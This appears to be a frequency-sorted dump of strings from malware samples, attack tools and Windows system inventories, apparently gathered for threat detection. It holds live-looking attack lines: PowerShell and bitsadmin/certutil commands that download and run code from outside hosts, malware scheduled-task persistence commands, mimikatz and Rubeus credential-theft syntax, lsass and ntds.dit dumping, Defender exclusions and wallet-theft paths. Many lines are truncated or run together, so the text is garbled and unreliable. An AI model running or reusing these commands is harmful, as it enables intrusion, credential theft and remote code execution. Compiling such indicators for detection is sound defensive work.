+      1 XHJvb3RcY2ltdjId2lubWdtdHM6e2ltcGVyc29uYXRpb25MZXZlbD1pbXBlcnNvbmF0ZX0hXFwSelect * from Win32_ProcessorArchiwum
+      1 \x.bat" & echo bitsadmin /complete \x.bat" & echo bitsadmin /cancel \x.bat" & echo start /b /min regsvr32.exe /s /n /i:"!=for /f %i in ('dir /a:-d /b /w 
+      1 x86_microsoft-windows-d..ommandline-ntdsutil_31bf3856ad364e35_10.0.26100.33822_none_cb335bb21eeaff44.manifest
+      1 x86_microsoft-windows-d..ommandline-ntdsutil_31bf3856ad364e35_10.0.26100.33822_none_cb335bb21eeaff44
+      1 x86_microsoft-windows-d..ommandline-ntdsutil_31bf3856ad364e35_10.0.26100.1_none_7c262556dfc2856d.manifest
+      1 x86_microsoft-windows-d..ommandline-ntdsutil_31bf3856ad364e35_10.0.26100.1_none_7c262556dfc2856d
+      1 x86_microsoft-windows-d..-ntdsutil.resources_31bf3856ad364e35_10.0.26100.32698_en-us_61ae120c24cb2fdf.manifest
+      1 x86_microsoft-windows-d..-ntdsutil.resources_31bf3856ad364e35_10.0.26100.32698_en-us_61ae120c24cb2fdf
+      1 x86_microsoft-windows-d..-ntdsutil.resources_31bf3856ad364e35_10.0.26100.1_en-us_1298a06ce5a86256.manifest
+      1 x86_microsoft-windows-d..-ntdsutil.resources_31bf3856ad364e35_10.0.26100.1_en-us_1298a06ce5a86256
+      1 x64/mimikatz.exe
+      1 <X509Objects><Certificate fileRef="EE5919949310111DDFAEC1B7B4F2597516564357.cer" subjectName="velociraptor-client.agenticir.si"><Subject><CN>velociraptor-client.agenticir.si</CN></Subject><SubjectKeyID computed="false" hash="6D00A86CFFC3730E3BBC4ACFCA3A8B89427EC980"/><SignatureAlgorithm oid="1.2.840.10045.4.3.3" hashName="SHA384" publicKeyName="ECDSA"/><PublicKeyAlgorithm oid="1.2.840.10045.2.1" p
+      1 WshShell.Run "cmd /c bitsadmin /transfer /download /priority highhttp://manage1lnk.pw
+      1 wow64_smsvchost_b03f5f7f11d50a3a_4.0.15912.0_none_99110ee1fe0e6023.manifest
+      1 wow64_microsoft-windows-sctasks_31bf3856ad364e35_10.0.26100.33822_none_e09500a1916c30d7\schtasks.exe
+      1 wow64_microsoft-windows-sctasks_31bf3856ad364e35_10.0.26100.1_none_9187ca465243b700\schtasks.exe
+      1 wow64_microsoft-windows-eapttls.resources_31bf3856ad364e35_10.0.26100.1_en-us_03ff99112aa3f07c.manifest
+      1 wow64_microsoft-windows-eapttls.resources_31bf3856ad364e35_10.0.26100.1_en-us_03ff99112aa3f07c
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.33822_none_0bda90fb0f726923.manifest
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.33822_none_0bda90fb0f726923
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_5b99ad6617c42c0b.manifest
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.7019_none_f35398eaf0b30ac2.manifest
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.7019_none_f35398eaf0b30ac2
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.1_none_5459e3b4a959687e.manifest
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.1_none_5459e3b4a959687e
+      1 WMI.ExecQuery(select __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process);
+      1 \WMI.ExecQuery(SELECT * FROM Win32_Processor);
+      1 winmgmts:\\.\root\securitycenter2/c schtasks /delete /f /tn
+      1 -WindowStyle Hidden -Command "IEX(New-Object System.Net.WebClient).DownloadString('http://176.124.206.88:9578/shell.ps1
+      1 \Windows\System32\en-US\certutil.exe.mui
+      1 :\Windows\system32\certutil.exe" -getreg CA\AuditFilter
+      1 windows/ntds/ntds.dit
+      1 \WindowsAzure\Logs\Plugins\Microsoft.Azure.AzureDefenderForServers.MDE.Windows\1.0.21.0\Bootstrap-2026.12.06T23.10.02.4359911Z.log
+      1 %windir%\system32\certutil.exe
+      1 Win32_ProcessStartup
+      1 Win32_Processroot\cimv2  
+      1 \whoami.exe\bitsadmin.exemysqldumpsql92frontbase4
+      1 .visitor112349911.info
+      1 \VirtualStore\certcheck.exe/c schtasks /create /SC MINUTE /MO 30 /TR %localappdata%\VirtualStore\certcheck.exe /TN VerifiedPublisherCertCheck /Ftopinambour.Properties.Resourcestopinambour.exe
+      1 victim was not locked, you need lock firstschtasks //create //sc minute //mo 1 //tn cleansweepcheck //trmbr overwritten, successfully.
+      1 UserName (ComputerName):OS:Keyboard Languages:GPU:Process Hacker 2Opera Crypto\User DataBraveSoftware\Ledger LiveExodus Wallet\ElectronCash\walletsBrowsers/c powershell -NoP -NonI -ExecutionPolicy Bypass -Command "$Resp = Invoke-WebRequest -Uri
+      1 "><Usage oid="1.3.6.1.5.5.7.3.1" name="Server Authentication"/></ExtendedKeyUsage><Flags value="80" CERT_CHAIN_RETURN_LOWER_QUALITY_CONTEXTS="true"/><ChainEngineInfo context="user"/><CertificateChain chainRef="{E970C477-C486-46FE-A6D5-EA6D7CDE9284}"><TrustStatus><ErrorStatus value="0"/><InfoStatus value="100" CERT_TRUST_HAS_PREFERRED_ISSUER="true"/></TrustStatus><ChainElement><Certificate fileRef=
+      1 "Uri"; value="http://10.10.1.20/uploads/kyc/CUS-777777/Rubeus.exe"
+      1 \UpdateTasks\JavaUpdatesTasksHosts\schtasks /create /F /ru SYSTEM /sc minute /mo 1 /tnUpdateChecker.ps1 & ping 127.0.0.1exeruner.exe
+      1 ume3\Temp\Rubeus.exe
+      1 uditpol /get /subcategory:"Certification Services" | Select-String "Cert"; "AuditFilter: " + ((certutil -getreg CA\AuditFilter | Select-String "AuditFilter") -join " "); "CertSvc: " + (Get-Service CertSvc).Status; "4886/4887 local 7d: " + (Get-WinEvent -FilterHashtable @{LogName="Security";Id=4886,4887;StartTime=(Get-Date).AddDays(-7)} -ErrorAction SilentlyContinue | Measure-Object).Count
+      1 ubject><CN>Renzon Cruz (admin)</CN></Subject><SubjectKeyID computed="false" hash="6437BBFAF4CD4B838BC23229DE3418823E143FD4"/><SignatureAlgorithm oid="1.2.840.113549.1.1.11" hashName="SHA256" publicKeyName="RSA"/><PublicKeyAlgorithm oid="1.2.840.113549.1.1.1" publicKeyName="RSA" publicKeyLength="2048"/><Issuer><CN>MizanChain-Root-CA</CN><DC>corp</DC><DC>mizanchain</DC><DC>com</DC></Issuer><SerialNu
+      1 tushttps://github.com/trufflesecurity/trufflehoghttps://github.com/3ndg4me/socathttps://github.com/sahadnk72/jecretzhttps://github.com/rhinosecuritylabs/pacuhttps://github.com/tylous/freeze.rshttps://github.com/d4stiny/forkplaygroundhttps://github.com/darkr4y/geaconhttps://github.com/pwntester/ysoserial.nethttps://github.com/afernandezb92/mimikatz-2.1.1-patchhttps://github.com/sinsinology/cve-2024
+      1 \Treasury
+      1 Treasury
+      1 Transcript stopped, output file is C:\WindowsAzure\Logs\Plugins\Microsoft.Azure.AzureDefenderForServers.MDE.Windows\1.0.21.0\Bootstrap-2026.12.06T23.10.02.4359911Z.log
+      1 THORcertutil.exe
+      1 The requested validity period is invalid. Confirm that the validity period or expiration date and time specified in the request does not extend beyond the validity period of the CA certificate, the certificate template, and the CA. The validity period of the CA can be verified by running the following commands: certutil -getreg ca\validityPeriod & certutil -getreg ca\ValdityPeriodUnits.
+      1 The Key Distribution Center (KDC) cannot find a suitable certificate to use for smart card logons, or the KDC certificate could not be verified. Smart card logon may not function correctly if this problem is not resolved. To correct this problem, either verify the existing KDC certificate using certutil.exe or enroll for a new KDC certificate.
+      1 The COM+ Services DLL (comsvcs.dll) was unable to load because allocation of thread local storage failed. %1%0
+      1 te, UserModeTime, KernelModeTime from Win32_Process
+      1 \Temp\Rubeus.exe
+      1 Temp\Rubeus.exe
+      1 \Temp\mk.exe
+      1 taskkill /F /IMSelect * from Win32_Process WHERE NameContent-Disposition: form-data; name="uploadfile"apkikhoj.comwww.exhonbanks.comseed-advertising.com--CLIPS--PARSE
+      1 taniumendpointindex.exe/mailto-deviceeventclassid-partnername-grpnameinvoke-mimikatzinvoke-mimikittenz/putterpanda/mimikittenz/webclient).downloadstring('https://raw.githubusercontent
+      1 @%SystemRoot%\system32\unregmp2.exe,-9911
+      1 System.Net.WebClient).DownloadFilecmd.exe /c schtasks /create /xml/tn "GoogleUpdateTask";cmd.exe /c delcmd.exe /c netsh interface ipv4 set dns name=/bot
+      1 System Info (systeminfo)-6to4 Configuration (Get-Net6to4Configuration).Proxy Configuration (netsh winhttp show proxy)1Teredo Configuration (Get-NetTeredoConfiguration)!Teredo State (Get-NetTeredoState)4IP-HTTPs Configuration (Get-NetIPHttpsConfiguration)$IP-HTTPs State (Get-NetIPHttpsState)9Certificate Store (my) (certutil -silent -store -user my)/Certificate Store (root) (certutil -store root)%NR
+      1 [system.Convert]::FromBase64Stringpowershell -ExecutionPolicy Bypass -File
+      1 \system32\schtasks.exe /Run /i /TN "\Microsoft\Windows\LanguageComponentsInstaller\ReconcileLanguageResources"
+      1 sysinternals process dump utilityc:\>procdump -ma -e 1 w3wp.exedefault dump filename: processname_yymmdd_hhmmss.dmpprocdump.exe -i [dump_folder]
+      1 \\.\%s:Win32_Process.Handle="%s"
+      1 \\.\%s:Win32_Process.Handle="%d"
+      1 steamnezox@mail.rushellexecute ( "schtasks.exe" , "/create /tn ""\windows\recoveryfilesetattrib ( @scriptdir & "\config.json" , "+s+h
+      1 \\%s\%s:Win32_Process.Handle="%lu"
+      1 %s\schtasks.exe
+      1 Software\Microsoft\Windows NT\CurrentVersion\Winlogonschtasks.exe /delete /tn
+      1 SOFTWARE\Microsoft\Windows Defender\Exclusions\PathsAdd-MpPreference -ExclusionPath "{0}" -ForceSOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunSoftware\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon
+      1 shell.run("schtasks.exe /create /f /tn \"
+      1 SHELLEXECUTE ( "schtasks" , "/create /tn " & $REGKEY & " /tr
+      1 SharePoint Web Controller ServiceX-Original-File:schtasks /create /tn "LogUpdate"
+      1         Sequence Number = 10250
+      1 select __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process
+      1 SELECT __RELPATH FROM Win32_Process
+      1 SELECT ProcessId, CommandLine, Name FROM Win32_Process WHERE Name = '%s' AND CommandLine LIKE '%%%s%%'
+      1 SELECT ProcessId, CommandLine, Name FROM Win32_Process WHERE Name = '%s'
+      1 Select Name from Win32_Process Where NameSET someOtherProgram=SomeOtherProgram.exeTASKKILL /IM
+      1 select name from Win32_Process where name='---'
+      1 SELECT Name FROM Win32_ProcessorSELECT SerialNumber FROM Win32_DiskDriveVM: Yes
+      1 SELECT * FROM Win32_Process WHERE ProcessId=
+      1 Select * from Win32_Process where ProcessId=
+      1 Select * From Win32_Process Where ParentProcessID={0}
+      1 Select * from Win32_Process WHERE handle =
+      1 SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName='explorer.exe'
+      1 Select * from Win32_ProcessSOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\RUN
+      1 Select * from Win32_NetworkLoginProfile where Name LIKE '%select * from Win32_UserAccountSELECT AddressWidth FROM Win32_Processor
+      1 SELECT * FROM __InstanceCreationEvent WITHIN 300 WHERE TargetInstance ISA 'Win32_Process' AND TargetInstance.Name = 'wsmprovhost.exe'
+      1 Select CommandLine from Win32_Process where Name='{0}'--cinit-find-
+      1 sekurlsa::pth/user:/domain:/ntlm:
+      1 sekurlsa::logonpasswords exit
+      1 sekurlsa::logonpasswordsdeleting c:\windows\temp\debug.bin
+      1 sekurlsa::logonpassword
+      1 sekurlsa::credmansekurlsa::dpapisekurlsa::dpapisystemsekurlsa::minidumpsekurlsa::processsekurlsa::sspsekurlsa::livesspsekurlsa::tspkgsekurlsa::ticketssekurlsa::kerberossekurlsa::ekeyssekurlsa::wdigestsekurlsa::msvlsadump::cachelsadump::secretslsadump::trustlsadump::samlsadump::lsalsadump::dcsynckerberos::clistkerberos::ptckerberos::hashkerberos::purgekerberos::tgtkerberos::pttkerberos::listkerbero
+      1 Securityalue="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbghelp.dll"
+      1 [SDP Network] Received result \Network Adapter(Mellanox ConnectX-5 Virtual Adapter _4)\Bytes Total/sec = 9911.397
+      1 schtasks %ws/Create /SC once /TN "" /TR "%ws" /ST %02d:%02d
+      1 schtasks /Stop /F /TN "Idle-Crawler Runner"Software\GigaClicks\Crawler
+      1 schtasks /Stop /F /TN "Idle~Crawler Runner"
+      1 schtasks /Stop /F /TN "I.C. Runner Procedure"schtasks /Stop /F /TN "IC Running Procedure"schtasks /Stop /F /TN "IC Runner Procedure"schtasks /Stop /F /TN "GB Runner"schtasks /Create /TN "Microsoft\Windows\Maintenance\I.C. Update Procedure" /XMLschtasks /Create /TN "Microsoft\Windows\Maintenance\IC Update Procedure" /XML\ExtHelper.exe" --SendInstLogs "\AdvHelper.exe" --SendInstLogs "\ExtRun.exe" --
+      1 schtasks /run /tn "pypi-py"
+      1 schtasks /run /tn "microsoft\windows\windows error reporting\queuereporting"
+      1 schtasks /run /tn "deleteself"
+      1 schtasks /run /tn bm
+      1 schtasks /run /i /tn "win_kms_key" >nul 
+      1 schtasks /run /i /tn\microsoft\windows\diskcleanup\silentcleanup
+      1 schtasks failed ({0}): {1}{2}
+      1 schtasks.exe /run /tn "WinSafe
+      1 schtasks.exe /run /tn "certenrollmentrepair"
+      1 schtasks.exe /query /tn "\microsoft\windows\appid\%s"
+      1 schtasks.exef
+      1 schtasks.exe /delete /f /tn XMLRPCSRV3
+      1 schtasks.exe /delete /f /tn
+      1 schtasks.exe /create /tn raserver /tr c:\users\
+      1 schtasks.exe /create /TN 'ProgramsUpdate\UpdateSecurity'
+      1 schtasks.exe /Create /TN "%hs" /TR "\"%s\" -run" /SC MINUTE /MO 5 /F 
+      1 schtasks.exe /create /tn "certenrollmentrepair" /tr "cmd.exe /c \"%s\"" /sc once /st %s /ru system /rl highest /f
+      1 schtasks.exe /create /tn attackiq task
+      1 schtasks.exe /create /st 
+      1 schtasks.exe /create /st
+      1 schtasks.exe /create /sc onlogon /tr ?xxx=usb infection from
+      1 schtasks.exe /create /sc once /st/tn pw /trpowershell.exe -c 'iwr http|iex
+      1 schtasks.exe /create /sc minute /tn
+      1 schtasks.exe /create /sc daily /tn
+      1 schtasks.exe /create /sc
+      1 schtasks.exe /create /f /xml
+      1 \schtasks.exe /create /f /tnhttp://walkonmoonnn.info/http://flytome.info//update6.txt\Microsoft\Internet Explorer\Quick Launch\User Pinned\TaskBar\Google Chrome.lnkREG ADD HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run /f /v updatervk=36sayiiii
+      1 schtasks.exe /create /f /tn "{
+      1 schtasks.exe /create /f /tn 
+      1 schtasks.exe /create /f /sc minute /mo 1 /tn "%s" /tr "%s"
+      1 schtasks.exe /create /f /sc minute
+      1 schtasks.exe /create /f
+      1 schtasks.exe /create 
+      1 schtasks.exe /change /tn XMLRPCSRV3 /disable/create /tn XMLRPCSRV3 /tr "%s" /sc monthly /f
+      1 \schtasks.exe
+      1 schtasks /end /tn
+      1 schtasks /delete /tn "WindowsUpdate" /f
+      1 schtasks /Delete /TN "WindowsLock" /FDestroying MBRcaptured by the Dark PrinceWindows is locked
+      1 schtasks /delete /tn WindowsLocker /f >nul 2>&1
+      1 schtasks /delete /tn "update service for windows service" /f
+      1 schtasks /Delete /TN "%s" /F
+      1 schtasks /delete /tn *lucky* /f
+      1 schtasks /delete /tn "LiberlyUpdate" /f
+      1 schtasks /delete /tn "deleteself" /f
+      1 schtasks/Delete/TN/Create/SC/RLHIGHEST/RUNT AUTHORITY\SYSTEM/TR[CLIPPER]
+      1  & schtasks /Delete /TN "
+      1 schtasks /delete /tn
+      1 @@schtasks /delete /f /tn rhaegal
+      1 schtasks /Delete /F /TN rhaegal
+      1 schtasks /Delete /F /TN drogon
+      1 schtasks /delete /f /tn
+      1 schtasks /delete
+      1 schtasks /Create /TN WinUpd /TR "\"%s\"" /SC ONLOGON /RL LIMITED /F
+      1 schtasks /create /tn "WindowsSystemService" /tr "\"%s\"" /sc onlogon /rl highest /f
+      1 schtasks /create /tn "Windows Security Update" /tr "%s" /sc onlogon /f
+      1 schtasks /create /tn "windowssecurityhealthservice" /xml 
+      1 schtasks /create /tn "WindowsPresetMonitorTask" /tr 
+      1 schtasks /create /tn \windows\diskcleanup\silentcleanupcovid 19- live-trackerwindows\temp\covid.exe=>sd flighttrackerviewhelptoolstripmenuitemfeaturecontrol\\feature_browser_emulationinmarsat_gatewayadmin_satcom :)inmarsatpartners.com/log-in/
+      1 schtasks /create /tn "u2_
+      1 schtasks /create /tn  /tr mshta http://
+      1 schtasks /create /tn "systemservicestools" /tr176.111.174.140/api/updat
+      1 schtasks /create /tn "\system\drivers\bios" /st 00:00 /sc minute /mo 10 /f /tr "{0}"\adobe
+      1 schtasks /create /tn "%s" /tr "%s\%s" /sc hourly /mo 1 /f
+      1 schtasks /create /tn "%s" /tr "%s" /sc onlogon /rl highest /f\application data\winsysdrv.exe
+      1 schtasks /create /tn "%s" /tr ""%s"" /sc onlogon /rl highest
+      1 schtasks /create /tn sideloadwatch /sc minute /mo 5 /ru system /rl highest/api/rig/enroll/api/rig/heartbeat
+      1 schtasks /create /tn "{}" /sc ONLOGON /tr "{}" /rl HIGHEST /f
+      1 schtasks /create /tn "%s_2" /tr "%s" /sc DAILY /mo 1 /f >nul 2>&1
+      1 schtasks /create /tn rtkaudiowatch /sc minute /mo 5 /ru system /rl highest /f /tr "%s" >nul 2>&1'fc-m4.exe';add-mppreference -exclusionprocess 'krig-miner.exe';add-mppreference -exclusionprocess 'ravcpl64.exe'}catch{}"
+      1 schtasks/create/tnRmmAgentCore/tr/sconlogon/rlhighest/f
+      1 schtasks /create /tn "microstartapp" /tr "%s" /sc onlogon /rl highest /f
+      1 schtasks /create /tn "microsoft\windows\updateorchestrator\securityupdate" /tr "
+      1 schtasks /Create /TN "Microsoft\Windows\Maintenance\WinCache" /TR "\"
+      1 schtasks /create /tn "Microsoft\Windows\Maintenance\SystemHealthCheck" /tr 
+      1 schtasks /Create /TN "Microsoft\Windows\Maintenance\IdleGC_Scheduler Run:GC_Scheduler Create:schtasks /Create /TN "Microsoft\Windows\Maintenance\IC Updater\SvcSupport.exe" --SendInstLogs "
+      1 schtasks /create /tn "microsoftedgeupdatetaskmachinecore" /xml "
+      1 schtasks /create /tn "microsoftedgeupdatetaskmachinecore" /xml 
+      1 schtasks /create /tn "deleteself" /tr "powershell -command remove-item -path '$exepath' -force"
+      1 schtasks /create /tn "bku
+      1 schtasks /create /tn area41 /tr C:\_Microsoft\Microsoft.exe /sc minute /mo 1\projecto jogo\System32\System32\
+      1 schtasks /create /tn "alis cloud" /tr "
+      1 = "schtasks /create /tn """ & $
+      1 schtasks /create /tn \
+      1 schtasks /create /tn 
+      1 schtasks /create /tn
+      1 schtasks /Create /SC ONSTART /TN "RunBSOD" /TR "
+      1 schtasks /create /sc onlogon /tn ":schname" /tr "\":path"\"  :vista
+      1 schtasks /CREATE /SC ONLOGON /TN Loki /TR
+      1 schtasks /create /sc onlogon /tn
+      1 schtasks /create/sc onlogon/sc onstart/sc onidleiex ((new-object net.webclient).downloadstring('
+      1 schtasks /Create /SC ONCE /TN viserion_%u /RU SYSTEM /TR "%ws" /ST
+      1 schtasks /create /SC ONCE /TN Troj /TR $fullpath /ST (Get-Date).AddMinutes(-2)
+      1 schtasks /Create /SC once /TN drogon /RU SYSTEM /TR
+      1 schtasks /create /sc minute /mo 2 /tn 
+      1 schtasks /create /sc minute /mo 20 /tn "test1" /tr
+      1 schtasks /create /sc minute /mo 1 /tn shadowdev /tr
+      1 schtasks /create /sc minute /mo 1 /tn Server /tr 
+      1 schtasks /Create /SC MINUTE /MO 15 /TN
+      1 schtasks /Create /SC minute /MO
+      1 schtasks /create /sc minute
+      1 schtasks /Create /SC HOURLY /MO %d /ST 00:%02d:00 /TN "%s" /TR "%s" /RU "SYSTEM"
+      1 schtasks /create /s $pc /u $u /p $p /tn $tn /tr "C:\ProgramData\$name" /sc once /st 00:00 /ru SYSTEM /f 2>$null
+      1 schtasks /Create /RU SYSTEM /SC ONSTART /TN rhaegal /TR "%ws /C Start \"\" \"%wsdispci.exe\"
+      1 schtasks /create /f /tn\pythonw.exe
+      1 schtasks /create /f /sc ONLOGON /RL HIGHEST /tn MSASCui /tr "'http
+      1 schtasks /create /f /sc onlogon /rl highest /tn
+      1 schtasks cr
+      1 schtasks /change /tn "360update" /disable > nul 2>&1cmd /c sc config "%s" start= disabled > nul 2>&1global\windowssecuritymutex
+      1 schtasksbinPath=Programs//nologoGoStringunlinkatopenfdatFullPathn
+      1 schtasksapprunlog1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16
+      1 \schtasks
+      1 "%s\certutil.exe" -urlcache -split -f "%s" "%s"
+      1 "%s\certutil.exe" -urlcache -split -
+      1 "%s\bitsadmin.exe" /transfer myJob_%u /download /priority foreground "%s" "%s"
+      1 %s\bitsadmin.exe" /transfer myjob_%u /download /priority foreground%s\certutil.exe" -urlcache -split -f%s\cmd.exe /cpreloaded_data
+      1 SAMizanVPNUser
+      1 \rundll32.exe\comsvcs.dll
+      1 RUN ( @COMSPEC & " /c schtasks /create /tn " &
+      1 .run "cmd /c bitsadmin /transfer /download /priority foreground ""http://
+      1 Rubeus.exeW
+      1         Rubeus.exe silver </des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> </user:USERNAME> </service:SPN> /ldap [/dc:DOMAIN_CONTROLLER] [/domain:DOMAIN] [/netbios:NETBIOS_DOMAIN] [/sid:DOMAIN_SID] [/dispalyname:PAC_FULL_NAME] [/badpwdcount:INTEGER] [/flags:TICKET_FLAGS] [/uac:UAC_FLAGS] [/groups:GROUP_IDS] [/pgid:PRIMARY_GID] [/homedir:HOMEDIR] [/homedrive:HOMEDRIVE] [/id:USER_ID] [/logoffti
+      1         Rubeus.exe silver </des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> </user:USERNAME> </service:SPN> /ldap [/dc:DOMA
+      1         Rubeus.exe s4u </ticket:BASE64 | /ticket:FILE.KIRBI> </impersonateuser:USER | /tgs:BASE64 | /tgs:FILE.KIRBI> /msdsspn:SERVItIKEP1AuthSet')]
+      1         Rubeus.exe s4u </ticket:BASE64 | /ticket:FILE.KIRBI> </impersonateuser:USER | /tgs:BASE64 | /tgs:FILE.KIRBI> /msdsspn:SERVICE/SERVER [/altservice:SERVICE] [/dc:DOMAIN_CONTROLLER] [/outfile:FILENAME] [/ptt] [/nowrap] [/opsec] [/self] [/proxyurl:https://KDC_PROXY/kdcproxy]
+      1         Rubeus.exe renew </ticket:BASE64 | /ticket:FILE.KIRBI> [/dc:DOMAIN_CONTROLLER] [/outfile:FILENAME] [/ptt] [/autorenew] [/nowrap]
+      1 <Rubeus.exeP
+      1         Rubeus.exe kerberoast </spn:user@domain.com | /spns:user1@domain.com,user2@domain.com> /enterprise </ticket:BASE64 | /ticket:FILE.KIRBI> [/nowrap]
+      1         Rubeus.exe kerbe
+      1         Rubeus.exe harvest [/monitorinterval:SECONDS] [/displayinterval:SECONDS] [/targetuser:USER] [/nowrap] [/registry:SOFTWARENAME] [/runfor:SECONDS]
+      1         Rubeus.exe harvest [/monitorinterval:SECONDS] [/displayint
+      1 <Rubeus.exeH
+      1        Rubeus.exe dump [/luid:LOGINID] [/user:USER] [/service:krbtgt] [/server:BLAH.DOMAIN.COM] [/nowrap]
+      1         Rubeus.exe dump [/luid:LOGINID] [/user:USER] [/service:krbtgt] [/server:BLAH.DOMAIN.COM] [/nowrap]
+      1         Rubeus.exe diamond /user:USER </password:PASSWORD [/enctype:DES|RC4|AES128|AES256] | /des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> [/createnetonly:C:\Windows\System32\cmd.exe] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/outfile:FILENAME] [/ptt] [/luid] [/nowrap] [/krbkey:HASH] [/ticketuser:USERNAME] [/ticketuserid:USER_ID] [/groups:GROUP_IDS] [/sids:EXTRA_SIDS]
+      1         Rubeus.exe diamond /user:USER </password:PASSWORD [/enctype:DES|RC4|AES128|AES256] | /des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> [/createnetonly:C:\Windows\System32\cmd.exe] [/domain:DOMAIN] [/dc:DOM
+      1         Rubeus.exe diamond /tgtdeleg [/createnetonly:C:\Windows\System32\cmd.exe] [/outfile:FILENAME] [/ptt] [/luid] [/nowrap] [/krbkey:HASH] [/ticketuser:USERNAME] [/ticketuserid:USER_ID] [/groups:GROUP_IDS] [/sids:EXTRA_SIDS]
+      1         Rubeus.exe diamond /tgtdeleg [/createnetonly:C:\Windows\System32\cm
+      1         Rubeus.exe asktgt /user:USER /\programdata\microsoft\windows defender advanced threat protection\platform\versions\10.8845.26090.1016-0\mssense.exe
+      1         Rubeus.exe asktgt /user:USER </password:PASSWORD [/enctype:DES|RC4|AES128|AES256] | /des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> /createnetonly:C:\Windows\System32\cmd.exe [/show] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/nowrap] [/opsec] [/nopac] [/oldsam] [/proxyurl:https://KDC_PROXY/kdcproxy] [/suppenctype:DES|RC4|AE
+      1         Rubeus.exe asktgt /user:USER /certificate:f063e6f4798af085946be6cd9d82ba3999c7ebac /createnetonly:C:\Windows\System32\cmd.exe [/show] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/suppenctype:DES|RC4|AES128|AES256] [/principaltype:principal|enterprise|x500|srv_xhost|srv_host|srv_inst] [/nowrap]
+      1         Rubeus.exe asktgt /user:USER /certificate:f063e6f4798af085946be6cd9d82ba3999c7ebac /createnetonly:C:\Windows\System32\cmd.exe [/show] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/suppenctype:DES|RC4|AES128|AES256] [/principaltype:principal|enterprise|x500|srv_xhost|srv_host|
+      1         Rubeus.exe asktgs </ticket:BASE64 | /ticket:FILE.KIRBI> </service:SPN1,SPN2,...> [/enctype:DES|RC4|AES128|AES256] [/dc:DOMAIN_CONTROLLER] [/outfile:FILENAME] [/ptt] [/nowrap] [/enterprise] [/opsec] </tgs:BASE64 | /tgs:FILE.KIRBI> [/targetdomain] [/u2u] [/targetuser] [/servicekey:PASSWORDHASH] [/asrepkey:ASREPKEY] [/proxyurl:https://KDC_PROXY/kdcproxy]
+      1         Rubeus.exe asktgs </ticket:BASE64 | /ticket:FILE.KIRBI> </service:SPN1,SPN2,...> [/enctype:DES|RC4|AES128|AES256] [/dc:DOMAIN
+      1 Rubeus.exe 
+      1         Rubeus.
+      1 rtMizanVPNUser
+      1 rr = [System.Convert]::FromBase64String($cert)
+      1 RROR mimikatz_doLocal ; "%s" module not found !
+      1 ROOT\CIMV2SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName = 'wsmprovhost.exe'NT AUTHORITY\SYSTEM
+      1     return [System.Security.Cryptography.X509Certificates.X509Certificate2]([System.Convert]::FromBase64String($CertStr))
+      1 restartvpn.phphttps://bitbucket.org/https://github.com/schtasks /query /v /fo list | findstr\openvpn\vpnservicesysteminfo > %temp%url_connect.php
+      1 _RELPATH, AddressWidth from Win32_Processor
+      1 reg add "hkcu\software\microsoft\windows\currentversion\run" /v "microsoft update" /t reg_sz /f /d "schtasks /run /tn
+      1 \red bull\loguploader\rclone.exe
+      1 \redbull\clientcloudupdater\rclone.exe
+      1 rclone.exe--ignore-existing--auto-confirm--multi-thread-streams--progress
+      1 rchisel
+      1 rbekhouche5.workers.dev/downloads/notarat.exeschtasks.exe /create /tn microsoftedgeupdatetaskmachineua /tr "\"local\notarat_
+      1 ransom:win32/ryukschtasks.zz
+      1 ://r2.ohyoulookstupid.win/-WebSession $S -UseBasicParsing).ContentInvoke-Expression (Invoke-WebRequest
+      1 query := wmi.ExecQuery("Select * from Win32_Process")
+      1 /q /c1> c:\windows\temp2>&1 && certutil -encodehex -fdo reg add hklm\&& del
+      1 PSEXESVC.exe
+      1 programdata\windowsupdatecheckpowershell -noprofileschtasks /create /tn nvtmupdatehelper.py" --tick --nocheckappdata\roaming\microsoft\windows\start menu\programs\startup
+      1 ProcessMiniDumpRequest failed: 0x%x
+      1 ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process
+      1 	Process Command Line:	"C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26100.4-0\MpCmdRun.exe" GetDeviceTicket -AccessKey E7D99112-5E14-FDD9-3EFD-B02DFDA6739F 
+      1 \procdump\x86\procdump.exe
+      1 \procdump\x86\dbghelp.dll
+      1 \procdump\x86\dbgcore.dll
+      1 \procdump\x64\procdump64.exe
+      1 procdump\x64dllSdb
+      1 \procdump\x64\dbghelp.dll
+      1 \procdump\x64\dbgcore.dll
+      1 procdump\x64\dbg
+      1 \procdump lsass  lsass.exe 
+      1 \procdump.exe-m/m
+      1 \procdump\arm64\procdump
+      1 \procdump\arm64\dbghelp.dll
+      1 \procdump\arm64\dbgcore.dll
+      1 procdump\arm64\db
+      1 <procdump64.exeP
+      1 \procdump64.exe
+      1 \print.exe\windows\ntds\ntds.dit
+      1 printdialog.exewindowsprintmanager.exe /c schtasks /create /f /rl highest /sc onlogon /tn "\microsoft\windows\management\autopilot\printhandler" /tr
